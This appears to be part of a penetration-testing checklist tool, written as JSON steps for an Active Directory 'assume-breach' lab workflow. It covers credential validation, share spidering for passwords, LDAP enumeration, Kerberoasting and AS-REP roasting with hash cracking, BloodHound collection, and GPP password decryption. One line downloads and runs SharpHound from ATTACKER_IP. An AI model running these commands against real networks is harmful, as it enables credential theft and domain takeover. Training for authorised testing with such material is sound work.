+   {
+    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local",
+    "explanation": "The single authoritative check that this credential is valid in the domain"
+   }
+  ],
+  "expected": "SMB  $DC_IP  445  DC01  [+] domain.local\\user:password — the [+] is the whole result. \"(Pwn3d!)\" additionally means that account is a local admin on that host.",
+  "interpretation": "A [+] means valid. STATUS_LOGON_FAILURE means the credential is wrong — re-read it for transcription errors before assuming it is dead. STATUS_ACCOUNT_LOCKED_OUT means stop: do not spray or retry, you will keep it locked. STATUS_PASSWORD_MUST_CHANGE means the credential is genuine but needs resetting (smbpasswd -r $DC_IP -U user). STATUS_NOT_SUPPORTED usually means NTLM is disabled and you must authenticate with Kerberos instead. Note the distinction that matters all the way down this workflow: a tool erroring is not the same as a tool working and finding nothing.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "[+] returned — credential valid; record it as validated in Loot"
+   },
+   {
+    "set": "blocked",
+    "when": "Account locked out, or must-change-password blocks use"
+   },
+   {
+    "set": "review",
+    "when": "Credential rejected — verify the exact string, the domain, and whether it is a local rather than domain account"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' --local-auth",
+    "explanation": "Treats the credential as a LOCAL account on that host instead of a domain account"
+   },
+   {
+    "cmd": "impacket-getTGT domain.local/user:password -dc-ip $DC_IP",
+    "explanation": "Validates via Kerberos and yields a .ccache — the fallback when NTLM is refused",
+    "note": "Then: export KRB5CCNAME=user.ccache and add -k -no-pass to impacket commands."
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local",
+    "explanation": "Confirms the credential over LDAP as well, which some hardened DCs allow when SMB is restricted"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "BloodHound CE",
+    "url": "https://github.com/SpecterOps/BloodHound"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: AD & Pivoting",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-active-directory-and-pivoting-cheat-sheet-af42c46fd67b"
+   }
+  ],
+  "scope": "domain",
+  "kind": "check"
+ },
+ {
+  "id": "v4-ad-05-hosts",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 5,
+  "env": "kali",
+  "title": "Authenticated host and service enumeration",
+  "objective": "Establish, for every assigned host, whether your credential authenticates and whether it grants local administrator.",
+  "description": "One validated domain credential rarely has the same rights everywhere. This is the step that finds the host where you are unexpectedly an admin.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "More than one assigned host in the workspace",
+    "need": "hosts"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local",
+    "explanation": "Authenticates to this host — \"(Pwn3d!)\" means local admin here"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local",
+    "explanation": "Your wrapper: sweeps SMB, LDAP, WinRM, MSSQL, RDP and SSH with the one credential",
+    "note": "Sweeping every protocol against one host can take several minutes on a slow lab box — measured over 150s against a Windows member server. That is the tool working, not a hang."
+   }
+  ],
+  "expected": "A [+] per host you can authenticate to, with \"(Pwn3d!)\" appended where the account is a local admin. Protocols that refuse the credential simply return [-].",
+  "interpretation": "(Pwn3d!) on any host is the single most valuable finding in this phase — it means code execution, and usually credentials in memory. The moment you see (Pwn3d!) on any host, stop enumerating and dump that host — local admin is code execution and almost always more credentials, and those creds open the next box faster than finishing the LDAP and Kerberos sweep will. Come back to the rest of the domain-wide steps afterward. A [+] without (Pwn3d!) still matters: it confirms the account is a valid domain principal on that box. Record which protocols answered on which host; WinRM or RDP access decides how you will return later.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "(Pwn3d!) on a host — go straight to credential dumping on it, then return here"
+   },
+   {
+    "set": "done_find",
+    "when": "Authentication recorded for every host, admin rights noted"
+   },
+   {
+    "set": "done_none",
+    "when": "Credential authenticates but is admin nowhere — a complete, useful result"
+   },
+   {
+    "set": "review",
+    "when": "A host refuses the credential while others accept it — may be a local-only or restricted account"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc winrm $IP -u user -p 'password' -d domain.local",
+    "explanation": "Checks WinRM specifically — a [+] here means evil-winrm will give you a shell"
+   },
+   {
+    "cmd": "nxc mssql $IP -u user -p 'password' -d domain.local",
+    "explanation": "Domain credential against MSSQL — often overlooked, and a common route to SYSTEM"
+   },
+   {
+    "cmd": "nxc rdp $IP -u user -p 'password' -d domain.local",
+    "explanation": "Confirms RDP before you spend time on xfreerdp"
+   }
+  ],
+  "tools": [],
+  "links": [],
+  "kind": "check",
+  "seeAlso": [
+   {
+    "id": "v3-ad-6b",
+    "title": "Credential dumping from compromised hosts",
+    "why": "where (Pwn3d!) leads — dump every credential the owned host stores"
+   }
+  ]
+ },
+ {
+  "id": "v3-ade-5",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 6,
+  "env": "kali",
+  "title": "SMB shares and accessible resources",
+  "objective": "Find every share your credential can read, and get the files out of the interesting ones.",
+  "description": "Moved early deliberately: shares are the cheapest route to a second credential in the OSCP AD set. Scripts, installer configs and handover notes left on a readable share routinely hold passwords.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --shares",
+    "explanation": "Lists shares on this host with your READ/WRITE permission against each"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus",
+    "explanation": "Walks every readable share and indexes the filenames to /tmp — read the JSON, then fetch what looks useful",
+    "note": "Walking every readable share takes minutes on a host with real content — measured over 150s. Let it finish; the JSON index is written at the end."
+   }
+  ],
+  "expected": "A share table: ADMIN$, C$, IPC$ and NETLOGON/SYSVOL are default. Anything else — Dev, Backups, Finance, Software — is what you came for. READ or WRITE appears beside the shares you can use.",
+  "interpretation": "A readable non-default share is a finding. SYSVOL and NETLOGON exist only on a domain controller, so target those at $DC_IP; a member server answers NT_STATUS_BAD_NETWORK_NAME for them, which is expected and not an error on your part. WRITE access to a share reachable by other users is a lateral-movement opportunity, not just a finding. If the share list is only the defaults with no readable extras, this check is complete and found nothing — that is a result, not a failure.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Readable non-default shares found and their contents pulled and searched"
+   },
+   {
+    "set": "done_none",
+    "when": "Only default shares, nothing readable beyond them — check complete"
+   },
+   {
+    "set": "review",
+    "when": "Shares listed but access denied throughout — revisit with a better credential later"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "smbclient //$DC_IP/SYSVOL -U 'domain.local/user%password' -c 'recurse;prompt;mget *'",
+    "explanation": "Recursively downloads SYSVOL from the DC — scripts there often contain credentials"
+   },
+   {
+    "cmd": "grep -rniE 'password|passwd|credential|secret|cpassword' ./ 2>/dev/null",
+    "explanation": "Searches everything you downloaded for credential material"
+   },
+   {
+    "cmd": "smbmap -H $IP -u user -p 'password' -d domain.local -r --depth 3",
+    "explanation": "Alternative share browser with a readable recursive tree"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --spider 'ShareName' --content",
+    "explanation": "Indexes one named share rather than all of them",
+    "note": "--spider_plus is not an nxc flag - it is a module, invoked as -M spider_plus. The built-in spider names its share with --spider, so this is the flag-based equivalent of indexing one named share."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "smbmap",
+    "url": "https://github.com/ShawnDEvans/smbmap"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "guides": [
+   {
+    "title": "SYSVOL & NETLOGON are DC-only shares",
+    "text": "SYSVOL and NETLOGON exist ONLY on Domain Controllers (the replicated GPO/script shares) and they ALWAYS exist on a DC — auto-created, required by AD — so hardcoding those names is safe. A member/workstation has neither (//<member>/SYSVOL = NT_STATUS_BAD_NETWORK_NAME), so point them at the DC ($DC_IP). CUSTOM shares vary per box — never hardcode those: list them first with --shares, then spider the interesting ones."
+   }
+  ],
+  "kind": "check"
+ },
+ {
+  "id": "v3-ad-2",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 7,
+  "env": "kali",
+  "title": "LDAP: users, groups, computers and account properties",
+  "objective": "Build the domain inventory — who exists, which groups matter, which hosts are joined, and which accounts carry risky properties.",
+  "description": "One consolidated LDAP pass. This replaces what used to be three separate tasks running the same queries through nxc, ldapsearch and windapsearch; the raw and third-party equivalents are under Alternatives if you need them.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "DC identified — LDAP lives on the DC",
+    "need": "dc"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users",
+    "explanation": "Every user account with its description, last-set and lockout state"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local -M get-desc-users",
+    "explanation": "Just the description fields — administrators really do leave passwords here"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --password-not-required --trusted-for-delegation",
+    "explanation": "Flags accounts exempt from password policy, and hosts trusted for unconstrained delegation"
+   }
+  ],
+  "expected": "A user list with descriptions, then a (possibly empty) set of accounts carrying the queried flags. A valid credential against a healthy DC always returns the user list; an empty result for a flag query means no accounts carry that flag.",
+  "interpretation": "Read the descriptions first — that is where a free second credential most often sits. On the flags: PASSWD_NOTREQD means the account is exempt from the password-length requirement, NOT that its password is blank; it is worth testing an empty password and worth noting, but it proves nothing by itself. adminCount=1 is stamped on an account that is, or once was, in a protected group, and AdminSDHolder leaves it set after the account is removed from that group — so treat it as \"worth investigating\", never as proof of current privilege; confirm present membership by reading the group itself. Unconstrained delegation on a computer is a serious finding worth following up in BloodHound.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "User, group and computer inventory captured, with notable account properties recorded"
+   },
+   {
+    "set": "done_none",
+    "when": "Inventory captured and no accounts carry risky properties — complete, nothing to chase"
+   },
+   {
+    "set": "review",
+    "when": "LDAP binds but returns far fewer objects than expected — you may be reading a filtered OU, so re-check the base DN"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(objectClass=user)' sAMAccountName description",
+    "explanation": "Raw LDAP equivalent — use when you need a filter nxc does not expose"
+   },
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(&(objectClass=user)(adminCount=1))' sAMAccountName memberOf",
+    "explanation": "Accounts stamped adminCount=1, with memberOf so you can check CURRENT membership"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --groups",
+    "explanation": "Group inventory, including the membership of the privileged groups"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --computers",
+    "explanation": "Domain-joined computer accounts with their OS versions"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --pass-pol",
+    "explanation": "Password and lockout policy — read this BEFORE any spraying so you do not lock accounts"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "windapsearch",
+    "url": "https://github.com/ropnop/windapsearch"
+   },
+   {
+    "label": "ldapdomaindump",
+    "url": "https://github.com/dirkjanm/ldapdomaindump"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: AD & Pivoting",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-active-directory-and-pivoting-cheat-sheet-af42c46fd67b"
+   },
+   {
+    "label": "AD User Enumeration Guide",
+    "url": "https://www.hackingarticles.in/active-directory-user-enumeration-a-comprehensive-guide/"
+   },
+   {
+    "label": "AD Enumeration with rpcclient",
+    "url": "https://www.hackingarticles.in/active-directory-enumeration-rpcclient/"
+   },
+   {
+    "title": "nxc ldap vs ldapsearch vs nxc_plus",
+    "text": "nxc ldap (stock Kali) = structured output + ready modules for the common queries — USE FIRST. Raw ldapsearch -x = the escape hatch for a custom filter nxc has no module for (LDIF output you grep). nxc_plus = one command that bundles the whole LDAP + roast + delegation sweep, but it's YOUR wrapper and won't be on exam Kali — so lean on nxc ldap as the primary."
+   },
+   {
+    "title": "What to DO with what LDAP gives you",
+    "text": "Description/memberOf with a password -> spray it (Credential Attacks). adminCount=1 user -> chase it in BloodHound (shortest path to DA). Account with an SPN -> Kerberoast. PASSWD_NOTREQD -> try a blank password. TRUSTED_FOR_DELEGATION -> delegation attack (Domain Escalation). Every username you pull -> users.txt for spraying/roasting."
+   }
+  ],
+  "scope": "domain",
+  "kind": "check"
+ },
+ {
+  "id": "v3-ade-6",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 8,
+  "env": "kali",
+  "title": "Kerberos account and service configuration",
+  "objective": "Identify accounts whose Kerberos configuration is attackable: service accounts with SPNs, accounts without pre-authentication, and delegation settings.",
+  "description": "SPN discovery and the Kerberos account checks are one phase, because they read the same attributes and lead to the same two attacks — Kerberoasting and AS-REP roasting.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "Time synced with the DC (step 3) — Kerberos is clock-sensitive",
+    "need": "dc"
+   },
+   {
+    "text": "users.txt present — build it on the Loot page under Export for spraying"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP",
+    "explanation": "Lists USER accounts with a registered SPN — these are the Kerberoastable ones"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users-export users.txt",
+    "explanation": "Writes the domain user list to users.txt — the AS-REP command below needs it, and nothing earlier in the workflow created it"
+   },
+   {
+    "cmd": "impacket-GetNPUsers domain.local/ -usersfile users.txt -dc-ip $DC_IP -no-pass",
+    "explanation": "AS-REP roasting against that user list: accounts with pre-auth disabled hand out a crackable hash with no credential at all",
+    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
+   }
+  ],
+  "expected": "GetUserSPNs prints a table of ServicePrincipalName, Name, MemberOf and PasswordLastSet, or \"No entries found!\". The export reports how many users it wrote. GetNPUsers then prints either $krb5asrep$ hashes, or one line per account explaining why not — \"doesn't have UF_DONT_REQUIRE_PREAUTH set\" for normal accounts and KDC_ERR_CLIENT_REVOKED for disabled ones such as Guest and krbtgt.",
+  "interpretation": "GetUserSPNs enumerates SPNs registered on USER accounts only, and that is the point: user-account passwords are human-chosen and crackable. Computer accounts also hold SPNs, but their passwords are 120-character machine-generated values, so roasting them is not worthwhile — do not confuse the two. A registered SPN proves only that the SPN is registered in AD; it does not prove the service is currently running or reachable, so confirm with a port scan before treating it as a live target. KDC_ERR_CLIENT_REVOKED is not a failure on your part — it means that account is disabled, which is normal for Guest, DefaultAccount and krbtgt. An empty result here is a genuine, complete finding: this domain has no conventional service accounts to roast. Mark it \"Complete — no findings\" and move on, rather than re-running the command with different tools.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "SPN or AS-REP hashes obtained — hand them to hashcat and record the result"
+   },
+   {
+    "set": "done_none",
+    "when": "Command ran cleanly and no user accounts carry SPNs / no accounts lack pre-auth — the check is COMPLETE"
+   },
+   {
+    "set": "blocked",
+    "when": "KRB_AP_ERR_SKEW or principal-unknown errors — fix time sync and name resolution in step 3 first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --kerberoasting kerb.out",
+    "explanation": "Finds and roasts SPN accounts in one step, writing hashes to a file"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --asreproast asrep.out",
+    "explanation": "AS-REP roasting driven from your validated credential instead of a username list"
+   },
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(&(objectClass=user)(servicePrincipalName=*))' sAMAccountName servicePrincipalName",
+    "explanation": "Raw LDAP view of user-account SPNs — note the objectClass=user filter that excludes computers"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerb.out /usr/share/wordlists/rockyou.txt",
+    "explanation": "Cracks Kerberoast (TGS-REP) hashes. AS-REP hashes are mode 18200."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "PowerSploit / PowerUp",
+    "url": "https://github.com/PowerShellMafia/PowerSploit"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Deep Dive into Kerberoasting",
+    "url": "https://www.hackingarticles.in/deep-dive-into-kerberoasting-attack/"
+   }
+  ],
+  "scope": "domain",
+  "kind": "check"
+ },
+ {
+  "id": "v3-ad-1",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 9,
+  "env": "kali",
+  "title": "BloodHound collection and relationship analysis",
+  "objective": "Collect the domain graph and read the shortest path from what you hold to Domain Admin.",
+  "description": "Moved early: ten minutes in the graph routinely saves an hour of guessing which host to attack next. Collect as your validated user, then re-collect later as any account you gain.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "DC reachable by name and clock synced (step 3)",
+    "need": "dc"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
+    "explanation": "Collects the graph from Kali and writes a zip ready to upload"
+   }
+  ],
+  "expected": "Progress lines per collection method, then a zip such as 20261125_bloodhound.zip. Some methods reporting partial or failed collection is normal for a non-privileged account.",
+  "interpretation": "-c All asks for every collection method; it does not guarantee you receive every relationship. As an ordinary domain user you reliably get objects, group memberships, ACLs and trusts, while session and local-group data depend on remote access to each host and will often be incomplete. Collecting again with higher privileges improves more than sessions and local admins — it can also expose LAPS readability, GMSA password reads, certificate templates and ACLs your first pass could not see. So treat an early graph as a partial map and re-collect after every privilege gain. Load the zip, then mark your own user as Owned before reading any path.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Graph collected, uploaded, and a path to higher privilege identified"
+   },
+   {
+    "set": "done_none",
+    "when": "Graph collected and analysed, and no path exists from your current account — re-collect after the next credential"
+   },
+   {
+    "set": "blocked",
+    "when": "Collection fails against the DC — check name resolution, clock skew and that LDAP is reachable"
+   }
+  ],
+  "install": "BloodHound CE and legacy BloodHound are different products with different ingestors and are not interchangeable. CE (current) runs as a web app and ingests the zip through its own UI; legacy BloodHound 4.x is a desktop app backed by neo4j. Check which one you have before collecting.",
+  "alternatives": [
+   {
+    "cmd": "sudo docker compose -f /opt/bloodhound/docker-compose.yml up -d",
+    "explanation": "BloodHound CE: starts the stack, then browse http://localhost:8080 and upload the zip under Administration → File Ingest",
+    "note": "CE path. Default credential is admin with a password printed in the container log on first run."
+   },
+   {
+    "cmd": "bloodhound-ce-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
+    "explanation": "CE-specific collector, if your distribution ships it separately from bloodhound-python"
+   },
+   {
+    "cmd": "neo4j console   # then, in another terminal: bloodhound",
+    "explanation": "LEGACY BloodHound 4.x only: start neo4j, launch the desktop GUI, drag the zip in",
+    "note": "Legacy path. Do not mix legacy zips into CE or vice versa."
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/SharpHound.exe C:\\Windows\\Temp\\sh.exe && C:\\Windows\\Temp\\sh.exe -c All",
+    "explanation": "Collect from a Windows foothold instead — gets session data a remote collector cannot",
+    "note": "Match the SharpHound version to your BloodHound version: CE and legacy need different builds."
+   },
+   {
+    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
+    "explanation": "Re-collect only the host-dependent methods after you gain admin somewhere"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "BloodHound CE",
+    "url": "https://github.com/SpecterOps/BloodHound"
+   },
+   {
+    "label": "SharpHound",
+    "url": "https://github.com/SpecterOps/SharpHound"
+   },
+   {
+    "label": "BloodHound.py",
+    "url": "https://github.com/dirkjanm/BloodHound.py"
+   },
+   {
+    "label": "BloodHound custom queries",
+    "url": "https://github.com/CompassSecurity/BloodHoundQueries"
+   }
+  ],
+  "guides": [
+   {
+    "label": "AD Attack Lab: Kerberoast + BloodHound",
+    "url": "https://medium.com/@shourya.kakkar/building-an-active-directory-attack-lab-kerberoasting-bloodhound-credential-guard-a-hands-on-e7c5db1e7cdd"
+   },
+   {
+    "label": "AD Enumeration: BloodHound",
+    "url": "https://www.hackingarticles.in/active-directory-enumeration-bloodhound/"
+   },
+   {
+    "label": "AD Enum with BloodHound-Python",
+    "url": "https://www.hackingarticles.in/active-directory-enumeration-with-bloodhound-python/"
+   }
+  ],
+  "scope": "domain",
+  "kind": "check"
+ },
+ {
+  "id": "v4-ad-10-review",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 10,
+  "env": "either",
+  "title": "Consolidate findings and decide the next move",
+  "objective": "Stop enumerating. Establish what you actually know, what is still assumed, and what the single best next action is.",
+  "description": "A review gate, not a command. The failure mode this phase exists to prevent is enumerating in circles while an obvious path sits unread in your own notes.",
+  "prereqs": [
+   {
+    "text": "Steps 1–9 either completed or consciously marked not applicable"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "Open the ◈ Findings page and read the AD overview",
+    "explanation": "Hosts, DC, services, validated credentials, accessible resources and outstanding checks in one view"
+   }
+  ],
+  "expected": "A clear statement you can say out loud: which hosts exist, which is the DC, which credentials are validated where, what you can read, and which checks returned nothing.",
+  "interpretation": "Separate confirmed facts from assumptions. \"The credential works on the DC\" is confirmed if you saw a [+]. \"This service account is privileged\" is an assumption until you have read the group membership. Anything unverified either becomes a check you run now, or an assumption you write down and stop relying on. If every check is complete and nothing points forward, go to step 11 for the conditional checks, then step 13.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A specific next action identified, with the evidence behind it recorded"
+   },
+   {
+    "set": "review",
+    "when": "No path forward yet — work step 11, then re-read this page"
+   }
+  ],
+  "tools": [],
+  "links": [],
+  "scope": "domain",
+  "kind": "check"
+ },
+ {
+  "id": "v3-ade-4",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 11,
+  "env": "kali",
+  "title": "Conditional: domain trusts",
+  "objective": "Determine whether this domain trusts another that is in scope.",
+  "conditional": {
+   "when": "the assigned target list spans more than one domain or forest, or BloodHound shows a trust edge. A single-domain OSCP AD set does not need this."
+  },
+  "description": "Trusts only matter if there is somewhere else to go. In the standard three-host OSCP AD set there usually is not.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'CN=System,DC=domain,DC=local' '(objectClass=trustedDomain)'",
+    "explanation": "Reads the trustedDomain objects directly — the reliable way now that the nxc module is gone"
+   }
+  ],
+  "expected": "ldapsearch prints \"result: 0 Success\" and one dn per trusted domain, or Success with no dn entries at all when the domain trusts nothing.",
+  "interpretation": "No trusts is the normal and expected answer in a single-domain lab — that is a complete check with no findings, not a failure. An inbound or bidirectional trust to a domain in your assigned scope is a genuine pivot opportunity; a trust to something outside your scope is out of bounds and must not be touched.",
+  "decision": [
+   {
+    "set": "done_none",
+    "when": "No trusts, or none inside the assigned scope — check complete"
+   },
+   {
+    "set": "done_find",
+    "when": "An in-scope trust exists and is recorded"
+   },
+   {
+    "set": "na",
+    "when": "Single-domain target set — this check does not apply"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local -M enum_trusts",
+    "explanation": "The old nxc trusts module",
+    "note": "REMOVED in current NetExec: it answers \"[REMOVED] This module moved to the --dc-list LDAP flag\" and enumerates nothing. That message is misleading too — --dc-list lists domain controllers, not trusts. Use the ldapsearch form above."
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --dc-list",
+    "explanation": "Lists the domain controllers with their addresses — useful, but it is not a trust check"
+   },
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'CN=System,DC=domain,DC=local' '(objectClass=trustedDomain)'",
+    "explanation": "Reads the trustedDomain objects directly"
+   },
+   {
+    "cmd": "nltest /domain_trusts /all_trusts",
+    "explanation": "From a Windows foothold — built in, no tooling required",
+    "note": "Windows host only."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PowerSploit / PowerUp",
+    "url": "https://github.com/PowerShellMafia/PowerSploit"
+   },
+   {
+    "label": "BloodHound CE",
+    "url": "https://github.com/SpecterOps/BloodHound"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "guides": [
+   {
+    "label": "AD Forest Trust Abuse",
+    "url": "https://www.hackingarticles.in/active-directory-forest-trust-abuse-child-to-root-domain-escalation/"
+   },
+   {
+    "title": "Where do these actually run?",
+    "text": "Kali-side (nxc, ldapsearch, impacket) run on YOUR attack box with a domain cred — use these first. nltest is built into Windows and runs on any foothold shell. PowerView cmdlets (Get-DomainTrust, and every Get-Domain* / Find-Domain* in the AD steps) are PowerShell and run ONLY on a domain-joined Windows shell AFTER you load PowerView: `. .\\PowerView.ps1`. PowerView itself comes from the 'PowerView / SharpView enumeration' step; move it to the box with the File Transfers section."
+   }
+  ],
+  "scope": "domain",
+  "kind": "check"
+ },
+ {
+  "id": "v3-ade-7",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 11,
+  "env": "kali",
+  "title": "Conditional: Group Policy and SYSVOL secrets",
+  "objective": "Find credentials left in Group Policy, and GPOs you can modify.",
+  "conditional": {
+   "when": "you can read SYSVOL, or BloodHound shows a writable GPO. Skip it if SYSVOL is unreadable."
+  },
+  "description": "The high-value, low-effort part is the GPP cpassword check — an AES key Microsoft published, so any cpassword you find is trivially decryptable.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "SYSVOL readable on the DC (step 6)",
+    "need": "dc"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local -M gpp_autologin -M gpp_password",
+    "explanation": "Hunts both GPP autologon credentials and cpassword values in SYSVOL"
+   }
+  ],
+  "expected": "A decrypted credential, or no output. No output means SYSVOL held no GPP secrets.",
+  "interpretation": "A recovered cpassword is a working credential — validate it (step 4) and then re-run the workflow from step 4 as that identity. No GPP secrets is the common case on a patched domain and is a complete check. Writable GPO permissions are an escalation route, but confirm them in BloodHound rather than inferring from file ACLs.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A credential recovered from Group Policy — validate it and loop to step 13"
+   },
+   {
+    "set": "done_none",
+    "when": "SYSVOL searched, no GPP secrets present — check complete"
+   },
+   {
+    "set": "na",
+    "when": "SYSVOL not readable with the credentials you hold"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "grep -rniE 'cpassword' ./SYSVOL/ 2>/dev/null",
+    "explanation": "Manual search of a SYSVOL copy you already downloaded in step 6"
+   },
+   {
+    "cmd": "gpp-decrypt '<cpassword-value>'",
+    "explanation": "Decrypts a cpassword string you found by hand"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PowerSploit / PowerUp",
